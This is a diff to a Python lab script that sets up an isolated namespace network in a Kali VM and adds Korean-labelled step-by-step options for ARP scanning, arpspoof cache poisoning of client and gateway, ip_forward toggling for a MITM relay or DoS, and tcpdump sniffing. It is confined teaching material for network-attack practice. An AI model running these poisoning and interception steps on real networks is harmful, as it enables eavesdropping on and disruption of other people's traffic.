@@ -440,6 +440,118 @@ def open_shell(network, role):
     os.execvp("ip", ["ip", "netns", "exec", target, shell])
 
 
+def _require_ns(network, *roles):
+    existing = existing_namespaces()
+    missing = [network.roles[r] for r in roles if network.roles[r] not in existing]
+    if missing:
+        print(
+            f"실습망 네임스페이스가 없습니다: {', '.join(missing)}\n"
+            f"먼저 다른 터미널에서 'sudo python3 -m practice.arp_network{network.prefix_arg}'를 실행하세요.",
+            file=sys.stderr,
+        )
+        return False
+    return True
+
+
+def run_ping(network, count):
+    if not _require_ns(network, "client"):
+        return 1
+    if not shutil.which("ping"):
+        print("필수 명령을 찾을 수 없습니다: ping", file=sys.stderr)
+        return 1
+    n = max(1, int(count))
+    os.execvp("ip", ["ip", "netns", "exec", network.client, "ping", "-c", str(n), "-W", "1", SERVER_IP])
+
+
+def run_scan(network):
+    if not _require_ns(network, "attacker"):
+        return 1
+    if not shutil.which("ping"):
+        print("필수 명령을 찾을 수 없습니다: ping", file=sys.stderr)
+        return 1
+    print(f"[*] 공격자({network.attacker})에서 LAN 대상 ARP 탐색 중…")
+    for target in (CLIENT_GATEWAY, CLIENT_IP):
+        subprocess.run(
+            ["ip", "netns", "exec", network.attacker, "ping", "-c", "1", "-W", "1", target],
+            stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            timeout=5,
+        )
+    print("\n[공격자가 수집한 LAN ARP 캐시 (atk0)]")
+    out = run("ip", "-n", network.attacker, "-4", "neigh", "show", "dev", "atk0").strip()
+    for line in (out.splitlines() or ["(수집된 항목 없음)"]):
+        print(f"  {line}")
+    return 0
+
+
+def run_forward(network, state):
+    if not _require_ns(network, "attacker"):
+        return 1
+    if state == "status":
+        val = run("ip", "netns", "exec", network.attacker, "sysctl", "-n", "net.ipv4.ip_forward").strip()
+        mode_desc = "MITM 중계 허용" if val == "1" else "포워딩 꺼짐 (스푸핑 시 패킷 드롭·DoS)"
+        print(f"{network.attacker} net.ipv4.ip_forward = {val} ({mode_desc})")
+        return 0
+    val = "1" if state == "on" else "0"
+    run("ip", "netns", "exec", network.attacker, "sysctl", "-q", "-w", f"net.ipv4.ip_forward={val}")
+    mode_desc = "MITM 중계 켜짐 (단말 통신 유지 + TTL 1 감소)" if val == "1" else "포워딩 꺼짐 (스푸핑 시 단말 통신 단절·DoS)"
+    print(f"[+] {network.attacker} net.ipv4.ip_forward = {val} — {mode_desc}")
+    return 0
+
+
+def run_poison(network, direction):
+    if not _require_ns(network, "attacker"):
+        return 1
+    if not shutil.which("arpspoof"):
+        print("필수 명령을 찾을 수 없습니다: arpspoof (sudo apt install -y dsniff)", file=sys.stderr)
+        return 1
+    fwd = run("ip", "netns", "exec", network.attacker, "sysctl", "-n", "net.ipv4.ip_forward").strip()
+    fwd_note = "1 (MITM 중계 중)" if fwd == "1" else "0 (포워딩 꺼짐 → 단말 통신 단절/DoS 상태. --forward on 으로 중계 전환 가능)"
+    print(f"[*] ARP 위조 주입 시작 (대상: {direction})")
+    print(f"    ip_forward : {fwd_note}")
+    print("    종료하려면 Ctrl+C (정상 ARP 재전송으로 캐시 복구)")
+
+    cmds = []
+    if direction in ("client", "both"):
+        cmds.append(["ip", "netns", "exec", network.attacker, "arpspoof", "-i", "atk0", "-t", CLIENT_IP, CLIENT_GATEWAY])
+    if direction in ("gateway", "both"):
+        cmds.append(["ip", "netns", "exec", network.attacker, "arpspoof", "-i", "atk0", "-t", CLIENT_GATEWAY, CLIENT_IP])
+
+    stopping = False
+
+    def request_stop(*_):
+        nonlocal stopping
+        stopping = True
+
+    for sig in (signal.SIGINT, signal.SIGTERM, signal.SIGHUP):
+        signal.signal(sig, request_stop)
+
+    procs = []
+    try:
+        for cmd in cmds:
+            procs.append(subprocess.Popen(cmd, stdin=subprocess.DEVNULL, start_new_session=True))
+        while not stopping and all(p.poll() is None for p in procs):
+            time.sleep(0.25)
+    finally:
+        print("\n[*] ARP 위조 중단 중… (정상 ARP 재전송 복구)")
+        for p in procs:
+            _stop_proc(p)
+        print("[+] ARP 위조 종료 완료.")
+    return 0
+
+
+def run_sniff(network, count):
+    if not _require_ns(network, "attacker"):
+        return 1
+    if not shutil.which("tcpdump"):
+        print("필수 명령을 찾을 수 없습니다: tcpdump", file=sys.stderr)
+        return 1
+    argv = ["ip", "netns", "exec", network.attacker, "tcpdump", "-ni", "atk0"]
+    if count and int(count) > 0:
+        argv.extend(["-c", str(int(count))])
+    argv.extend(["arp", "or", "icmp"])
+    os.execvp("ip", argv)
+
+
 def main():
     parser = argparse.ArgumentParser(description="Kali VM 내부에 격리된 IPv4 실습망을 준비합니다.")
     parser.add_argument(
@@ -450,7 +562,22 @@ def main():
     parser.add_argument("--no-ping", action="store_true", help="2초 주기 client→server 자동 ping 끄기")
     parser.add_argument("--no-capture", action="store_true", help="대시보드 연동용 tshark 패킷 캡처 끄기")
     mode = parser.add_mutually_exclusive_group()
-    mode.add_argument("--attack", action="store_true", help="공격자 네임스페이스에서 et_arp_spoof.sh 실행")
+    mode.add_argument("--attack", action="store_true", help="공격자 네임스페이스에서 et_arp_spoof.sh 일괄 실행")
+    mode.add_argument("--ping", nargs="?", const=3, type=int, metavar="N", help="단말에서 서버로 N회 ping (기본 3회)")
+    mode.add_argument("--scan", action="store_true", help="공격자에서 LAN 대상(게이트웨이·단말) ARP 탐색")
+    mode.add_argument(
+        "--poison",
+        nargs="?",
+        const="both",
+        choices=("both", "client", "gateway"),
+        help="ip_forward 변경 없이 순수 위조 ARP만 주입 (both|client|gateway)",
+    )
+    mode.add_argument(
+        "--forward",
+        choices=("on", "off", "status"),
+        help="공격자 ip_forward 수동 전환/조회 (off=통신단절 DoS, on=MITM 중계)",
+    )
+    mode.add_argument("--sniff", nargs="?", const=10, type=int, metavar="N", help="공격자(atk0)에서 ARP/ICMP 패킷 N개 감청 (0=무제한)")
     mode.add_argument("--status", action="store_true", help="단말·공격자·게이트웨이 MAC과 ARP 캐시 출력")
     mode.add_argument(
         "--shell",
@@ -471,7 +598,11 @@ def main():
     except ValueError as exc:
         parser.exit(2, f"{exc}\n")
 
-    if args.cleanup or args.attack or args.status or args.shell:
+    if (
+        args.cleanup or args.attack or args.status or args.shell
+        or args.ping is not None or args.scan or args.poison is not None
+        or args.forward is not None or args.sniff is not None
+    ):
         try:
             if args.cleanup:
                 removed, errors = network.cleanup_existing()
@@ -486,6 +617,16 @@ def main():
                 return 0
             if args.attack:
                 return run_attack(network)
+            if args.ping is not None:
+                return run_ping(network, args.ping)
+            if args.scan:
+                return run_scan(network)
+            if args.poison is not None:
+                return run_poison(network, args.poison)
+            if args.forward is not None:
+                return run_forward(network, args.forward)
+            if args.sniff is not None:
+                return run_sniff(network, args.sniff)
             if args.status:
                 return show_status(network)
             return open_shell(network, args.shell)
@@ -520,10 +661,15 @@ def main():
                 f"  게이트웨이 {network.gateway}  br-lan {CLIENT_GATEWAY}/24 (cl-br, atk-br)"
                 f"  server-lan0 {SERVER_GATEWAY}/24\n"
                 f"  서버       {network.server}  server0 {SERVER_IP}/24\n"
-                "\n자주 쓰는 명령:\n"
-                f"  공격 실행  sudo python3 -m practice.arp_network{network.prefix_arg} --attack\n"
-                f"  ARP 확인   sudo python3 -m practice.arp_network{network.prefix_arg} --status\n"
-                f"  셸 진입    sudo python3 -m practice.arp_network{network.prefix_arg} --shell client\n"
+                "\n빠른 실행 (2줄):\n"
+                f"  공격 일괄  sudo python3 -m practice.arp_network{network.prefix_arg} --attack\n"
+                "\n단계별 실습 옵션:\n"
+                f"  정상 통신  sudo python3 -m practice.arp_network{network.prefix_arg} --ping 3\n"
+                f"  LAN 탐색   sudo python3 -m practice.arp_network{network.prefix_arg} --scan\n"
+                f"  ARP 위조   sudo python3 -m practice.arp_network{network.prefix_arg} --poison both\n"
+                f"  포워딩     sudo python3 -m practice.arp_network{network.prefix_arg} --forward on\n"
+                f"  패킷 감청  sudo python3 -m practice.arp_network{network.prefix_arg} --sniff 10\n"
+                f"  상태 확인  sudo python3 -m practice.arp_network{network.prefix_arg} --status\n"
                 "이 터미널에서 Ctrl+C를 누르면 실습망을 정리합니다.",
                 flush=True,
             )
